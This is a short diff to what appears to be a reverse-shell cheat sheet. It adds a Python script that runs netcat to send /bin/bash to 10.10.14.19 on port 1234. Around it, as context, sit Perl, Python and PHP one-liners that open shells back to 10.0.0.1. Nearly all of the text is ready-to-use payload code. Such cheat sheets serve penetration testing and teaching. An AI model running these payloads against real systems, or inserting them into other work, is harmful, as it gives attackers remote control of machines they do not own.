@@ -179,6 +179,16 @@ perl -e 'use Socket;$i="10.0.0.1";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotob
 ```python
 python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
 ```
+or a python script
+```sh
+#!/usr/bin/env python
+import os
+import sys
+try:
+     os.system('nc -e /bin/bash 10.10.14.19 1234')
+except:
+     sys.exit()
+```
 * PHP
 ```php
 php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
